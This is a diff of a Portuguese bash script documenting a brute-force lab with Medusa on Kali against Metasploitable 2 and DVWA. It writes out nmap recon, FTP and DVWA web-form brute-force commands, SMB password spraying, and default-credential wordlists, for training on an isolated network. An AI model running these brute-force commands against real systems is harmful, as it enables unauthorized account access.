@@ -1,47 +1,42 @@
 #!/usr/bin/env bash
-# ================================================================================
-#  lab.sh — Comandos do laboratório de força bruta com Medusa + Kali Linux
-#  USO EXCLUSIVO EM LABORATÓRIO ISOLADO (rede host-only), contra VMs próprias
-#  propositalmente vulneráveis (Metasploitable 2 / DVWA).
+# =============================================================================
+#  lab.sh - Comandos do laboratorio de forca bruta com Medusa + Kali Linux
+#  USO EXCLUSIVO EM LABORATORIO ISOLADO (rede host-only), contra VMs proprias
+#  propositalmente vulneraveis (Metasploitable 2 / DVWA).
 #
-#  Este script NÃO roda tudo de uma vez. Ele documenta e organiza os comandos.
-#  Rode cada bloco conscientemente, ajustando o IP do alvo.
+#  Estes sao os comandos executados no laboratorio documentado no README.
+#  Rode cada bloco conscientemente, ajustando o IP do alvo se necessario.
 # =============================================================================
 
-set -u
+ALVO="192.168.56.101"
 
-# ----- Configuração -----------------------------------------------------------
-ALVO="192.168.56.101"          # IP do Metasploitable 2 (ajuste para o seu)
-WL_DIR="$(dirname "$0")/../wordlists"
-mkdir -p logs
+# ----- Preparacao: pasta e wordlists -----------------------------------------
+mkdir -p ~/lab && cd ~/lab || exit 1
+printf "msfadmin\nuser\nadmin\nroot\nservice\npostgres\nsys\nklog\nftp\nguest\n" > users.txt
+printf "123456\npassword\nadmin\nroot\ntoor\nqwerty\nuser\nservice\npostgres\nmsfadmin\n" > passwords.txt
 
-echo "[*] Alvo: $ALVO"
-echo "[*] Wordlists em: $WL_DIR"
-echo
-
-# ----- Passo 0: conectividade -------------------------------------------------
+# ----- Passo 0: conectividade ------------------------------------------------
 # ping -c 3 "$ALVO"
 
-# ----- Passo 1: reconhecimento ------------------------------------------------
+# ----- Passo 1: reconhecimento -----------------------------------------------
 # nmap -sV -p 21,80,139,445 "$ALVO"
 
-# ----- Cenário 1: FTP ---------------------------------------------------------
-# medusa -h "$ALVO" -u msfadmin -P "$WL_DIR/passwords.txt" -M ftp -t 4 -f -v 4
-# medusa -h "$ALVO" -U "$WL_DIR/users.txt" -P "$WL_DIR/passwords.txt" -M ftp -t 4 -O logs/ftp.log
+# ----- Cenario 1: FTP ----------------------------------------------------------
+# medusa -h "$ALVO" -u msfadmin -P passwords.txt -M ftp -t 4 -f
+# ftp "$ALVO"      # validacao manual: msfadmin / msfadmin
 
-# ----- Cenário 2: DVWA (web-form) ---------------------------------------------
-# Defina o PHPSESSID capturado no navegador (DVWA Security = Low):
-# COOKIE="PHPSESSID=COLE_AQUI; security=low"
-# medusa -h "$ALVO" -u admin -P "$WL_DIR/passwords.txt" -M web-form \
-#   -m FORM:"/dvwa/vulnerabilities/brute/index.php" \
-#   -m FORM-DATA:"GET&username=^USER^&password=^PASS^&Login=Login" \
-#   -m DENY-SIGNAL:"Username and/or password incorrect" \
-#   -m COOKIE:"$COOKIE" -t 4 -v 4
+# ----- Cenario 2: DVWA (web-form) ---------------------------------------------
+# curl -s -c cookie.txt -d "username=admin&password=password&Login=Login" \
+#   "http://$ALVO/dvwa/login.php" -o /dev/null
+# SESS=$(grep PHPSESSID cookie.txt | awk '{print $7}'); echo "$SESS"
+# medusa -h "$ALVO" -u admin -P passwords.txt -M web-form \
+#   -m FORM:"/dvwa/vulnerabilities/brute/" \
+#   -m FORM-DATA:"get?username=&password=&Login=Login" \
+#   -m DENY-SIGNAL:"incorrect" \
+#   -m CUSTOM-HEADER:"Cookie: PHPSESSID=$SESS; security=low" -t 2 -f
 
-# ----- Cenário 3: SMB (password spraying) -------------------------------------
-# enum4linux -U "$ALVO"
-# nmap --script smb-enum-users -p 445 "$ALVO"
-# medusa -h "$ALVO" -U "$WL_DIR/users.txt" -p "msfadmin" -M smbnt -t 1 -O logs/smb.log
-# medusa -h "$ALVO" -U "$WL_DIR/users.txt" -P "$WL_DIR/spray-passwords.txt" -M smbnt -t 1
+# ----- Cenario 3: SMB (enumeracao + password spraying) -------------------------
+# enum4linux -U "$ALVO" | grep "user:"
+# medusa -h "$ALVO" -U users.txt -p msfadmin -M smbnt -t 1
 
-echo "[*] Descomente e rode cada bloco conforme a etapa do laboratório."
+echo "[*] Wordlists criadas em ~/lab. Descomente e rode cada bloco conforme a etapa."
